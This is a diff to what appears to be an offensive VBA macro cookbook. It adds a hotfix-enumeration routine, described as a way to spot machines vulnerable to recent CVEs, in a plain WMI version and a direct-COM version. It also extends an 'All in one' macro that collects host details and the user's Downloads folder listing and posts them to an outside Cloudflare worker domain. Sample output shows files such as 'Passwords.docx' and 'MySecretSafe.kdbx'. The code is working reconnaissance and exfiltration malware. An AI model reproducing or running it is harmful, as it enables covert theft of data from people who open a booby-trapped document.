@@ -456,8 +456,115 @@ Public Sub Main()
 End Sub
 ```
 
+### Get Installed Hotfixes
+Useful for knowing if the machine is outdated and vulnerable to recent CVEs
+#### Using default VBS functions
+```vbs
+Private Function GetHotfixes() As String
+    Dim wmi As Object, results As Object, item As Object
+    Dim out As String
+
+    On Error GoTo ErrHandler
+    Set wmi = GetObject("winmgmts:\\.\root\cimv2")
+    Set results = wmi.ExecQuery("SELECT HotFixID, Description, InstalledOn FROM Win32_QuickFixEngineering")
+
+    For Each item In results
+        out = out & "  " & item.HotFixID
+        If Len(item.Description & "") > 0 Then out = out & "  " & item.Description
+        If Len(item.InstalledOn & "") > 0 Then out = out & "  (" & item.InstalledOn & ")"
+        out = out & vbCrLf
+    Next item
+
+    If Len(out) = 0 Then out = "  (none)" & vbCrLf
+    GetHotfixes = out
+    Debug.Print GetHotfixes
+    Exit Function
+
+ErrHandler:
+    GetHotfixes = "  (WMI error: " & Err.Description & ")" & vbCrLf
+End Function
+```
+#### Using direct SysCalls
+```vbs
+Private Declare PtrSafe Function CoCreateInstance Lib "ole32.dll" ( _
+    ByRef rclsid As Any, _
+    ByVal pUnkOuter As LongPtr, _
+    ByVal dwClsContext As Long, _
+    ByRef riid As Any, _
+    ByRef ppv As LongPtr) As Long
+
+Private Declare PtrSafe Sub CopyMemory Lib "kernel32.dll" Alias "RtlMoveMemory" ( _
+    ByRef Destination As Any, _
+    ByRef Source As Any, _
+    ByVal Length As LongPtr)
+
+Private Const CLSCTX_INPROC_SERVER      As Long = &H1
+
+Private Function GetObjectFromPtr(ByVal ptr As LongPtr) As Object
+    Dim obj As Object
+    #If Win64 Then
+        CopyMemory obj, ptr, CLngPtr(8)
+    #Else
+        CopyMemory obj, ptr, CLngPtr(4)
+    #End If
+    Set GetObjectFromPtr = obj
+End Function
+
+' ============================================================
+'  Installed Hotfixes  (WMI via CoCreateInstance)
+' ============================================================
+
+Private Function GetHotfixes() As String
+    Dim hr As Long, pLocator As LongPtr
+    Dim locator As Object, services As Object
+    Dim results As Object, item As Object
+    Dim out As String
+
+    ' CLSID_SWbemLocator {76A64158-CB41-11D1-8B02-00600806D9B6}
+    Dim clsid(0 To 15) As Byte
+    clsid(0) = &H58: clsid(1) = &H41: clsid(2) = &HA6: clsid(3) = &H76
+    clsid(4) = &H41: clsid(5) = &HCB: clsid(6) = &HD1: clsid(7) = &H11
+    clsid(8) = &H8B: clsid(9) = &H2:  clsid(10) = &H0: clsid(11) = &H60
+    clsid(12) = &H8: clsid(13) = &H6: clsid(14) = &HD9: clsid(15) = &HB6
+
+    ' IID_IDispatch {00020400-0000-0000-C000-000000000046}
+    Dim iid(0 To 15) As Byte
+    iid(0) = &H0:  iid(1) = &H4:  iid(2) = &H2:  iid(3) = &H0
+    iid(4) = &H0:  iid(5) = &H0:  iid(6) = &H0:  iid(7) = &H0
+    iid(8) = &HC0: iid(9) = &H0:  iid(10) = &H0: iid(11) = &H0
+    iid(12) = &H0: iid(13) = &H0: iid(14) = &H0: iid(15) = &H46
+
+    hr = CoCreateInstance(clsid(0), 0, CLSCTX_INPROC_SERVER, iid(0), pLocator)
+    If hr < 0 Then
+        GetHotfixes = "  (COM error &H" & Hex$(hr) & ")" & vbCrLf
+        Exit Function
+    End If
+
+    On Error GoTo ErrHandler
+    Set locator = GetObjectFromPtr(pLocator)
+    Set services = locator.ConnectServer(".", "root\cimv2")
+    Set results = services.ExecQuery( _
+        "SELECT HotFixID, Description, InstalledOn FROM Win32_QuickFixEngineering")
+
+    For Each item In results
+        out = out & "  " & item.HotFixID
+        If Len(item.Description & "") > 0 Then out = out & "  " & item.Description
+        If Len(item.InstalledOn & "") > 0 Then out = out & "  (" & item.InstalledOn & ")"
+        out = out & vbCrLf
+    Next item
+
+    If Len(out) = 0 Then out = "  (none)" & vbCrLf
+    GetHotfixes = out
+    Debug.Print GetHotfixes
+    Exit Function
+
+ErrHandler:
+    GetHotfixes = "  (WMI error: " & Err.Description & ")" & vbCrLf
+End Function
+```
+
 ### All in one
-Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain
+Performs all the enumeration functions, saves the results in a string and exfiltrates it to a CloudFlare worker domain - pastes.loudandstealthy.workers.dev
 ```vbs
 Option Explicit
 
@@ -554,6 +661,14 @@ Private Declare PtrSafe Function QueryServiceStatus Lib "advapi32.dll" ( _
 Private Declare PtrSafe Function CloseServiceHandle Lib "advapi32.dll" ( _
     ByVal hSCObject As LongPtr) As Long
 
+' --- COM ---
+Private Declare PtrSafe Function CoCreateInstance Lib "ole32.dll" ( _
+    ByRef rclsid As Any, _
+    ByVal pUnkOuter As LongPtr, _
+    ByVal dwClsContext As Long, _
+    ByRef riid As Any, _
+    ByRef ppv As LongPtr) As Long
+
 ' --- Memory / Timing ---
 Private Declare PtrSafe Sub CopyMemory Lib "kernel32.dll" Alias "RtlMoveMemory" ( _
     ByRef Destination As Any, _
@@ -597,6 +712,8 @@ Private Const NetSetupDomainName        As Long = 3
 Private Const TOKEN_QUERY               As Long = &H8
 Private Const TOKEN_GROUPS_CLASS        As Long = 2
 
+Private Const CLSCTX_INPROC_SERVER      As Long = &H1
+
 Private Const SC_MANAGER_CONNECT        As Long = &H1
 Private Const SERVICE_QUERY_STATUS      As Long = &H4
 Private Const SERVICE_START             As Long = &H10
@@ -617,6 +734,16 @@ End Function
 
 Private Function ReadLong(ByVal base As LongPtr, ByVal offset As Long) As Long
     CopyMemory ReadLong, ByVal (base + offset), CLngPtr(4)
+End Function
+
+Private Function GetObjectFromPtr(ByVal ptr As LongPtr) As Object
+    Dim obj As Object
+    #If Win64 Then
+        CopyMemory obj, ptr, CLngPtr(8)
+    #Else
+        CopyMemory obj, ptr, CLngPtr(4)
+    #End If
+    Set GetObjectFromPtr = obj
 End Function
 
 ' ============================================================
@@ -889,6 +1016,57 @@ ErrHandler:
 End Function
 
 ' ============================================================
+'  Installed Hotfixes  (WMI via CoCreateInstance)
+' ============================================================
+
+Private Function GetHotfixes() As String
+    Dim hr As Long, pLocator As LongPtr
+    Dim locator As Object, services As Object
+    Dim results As Object, item As Object
+    Dim out As String
+
+    ' CLSID_SWbemLocator {76A64158-CB41-11D1-8B02-00600806D9B6}
+    Dim clsid(0 To 15) As Byte
+    clsid(0) = &H58: clsid(1) = &H41: clsid(2) = &HA6: clsid(3) = &H76
+    clsid(4) = &H41: clsid(5) = &HCB: clsid(6) = &HD1: clsid(7) = &H11
+    clsid(8) = &H8B: clsid(9) = &H2:  clsid(10) = &H0: clsid(11) = &H60
+    clsid(12) = &H8: clsid(13) = &H6: clsid(14) = &HD9: clsid(15) = &HB6
+
+    ' IID_IDispatch {00020400-0000-0000-C000-000000000046}
+    Dim iid(0 To 15) As Byte
+    iid(0) = &H0:  iid(1) = &H4:  iid(2) = &H2:  iid(3) = &H0
+    iid(4) = &H0:  iid(5) = &H0:  iid(6) = &H0:  iid(7) = &H0
+    iid(8) = &HC0: iid(9) = &H0:  iid(10) = &H0: iid(11) = &H0
+    iid(12) = &H0: iid(13) = &H0: iid(14) = &H0: iid(15) = &H46
+
+    hr = CoCreateInstance(clsid(0), 0, CLSCTX_INPROC_SERVER, iid(0), pLocator)
+    If hr < 0 Then
+        GetHotfixes = "  (COM error &H" & Hex$(hr) & ")" & vbCrLf
+        Exit Function
+    End If
+
+    On Error GoTo ErrHandler
+    Set locator = GetObjectFromPtr(pLocator)
+    Set services = locator.ConnectServer(".", "root\cimv2")
+    Set results = services.ExecQuery( _
+        "SELECT HotFixID, Description, InstalledOn FROM Win32_QuickFixEngineering")
+
+    For Each item In results
+        out = out & "  " & item.HotFixID
+        If Len(item.Description & "") > 0 Then out = out & "  " & item.Description
+        If Len(item.InstalledOn & "") > 0 Then out = out & "  (" & item.InstalledOn & ")"
+        out = out & vbCrLf
+    Next item
+
+    If Len(out) = 0 Then out = "  (none)" & vbCrLf
+    GetHotfixes = out
+    Exit Function
+
+ErrHandler:
+    GetHotfixes = "  (WMI error: " & Err.Description & ")" & vbCrLf
+End Function
+
+' ============================================================
 '  HTTP POST (MSXML2)
 ' ============================================================
 
@@ -949,6 +1127,9 @@ Public Sub Main()
     s = s & "[CONTENTS DOWNLOADS]" & vbCrLf
     s = s & ListFolder(Environ$("USERPROFILE") & "\Downloads") & vbCrLf
 
+    s = s & "[INSTALLED HOTFIXES]" & vbCrLf
+    s = s & GetHotfixes() & vbCrLf
+
     s = s & String$(50, "=")
 
     Debug.Print s
@@ -999,12 +1180,18 @@ Public Sub Main()
     s = s & "  Passwords.docx" & vbCrLf
     s = s & "  MySecretSafe.kdbx" & vbCrLf
     s = s & "" & vbCrLf
+    s = s & "[INSTALLED HOTFIXES]" & vbCrLf
+    s = s & "  KB5127694  Update  (11/16/2026)" & vbCrLf
+    s = s & "  KB5121794  Update  (11/10/2026)" & vbCrLf
+    s = s & "  KB5128942  Update  (11/10/2026)" & vbCrLf
+    s = s & "  KB5132061  Security Update  (11/16/2026)" & vbCrLf
+    s = s & "  KB5132688  Security Update  (11/11/2026)" & vbCrLf
+    s = s & "" & vbCrLf
     s = s & "==================================================" & vbCrLf
 
     Dim jsonBody As String
     jsonBody = "{""title"":""" & Format$(Now, "yyyy-mm-dd hh:nn:ss") & _
                """,""content"":""" & JsonEscape(s) & """}"
-    HttpPostJson "https://pastes.loudandstealthy.workers.dev/", jsonBody
+    HttpPostJson "https://pastes.loudandstealthy.workers.dev", jsonBody
 End Sub
-
 ```
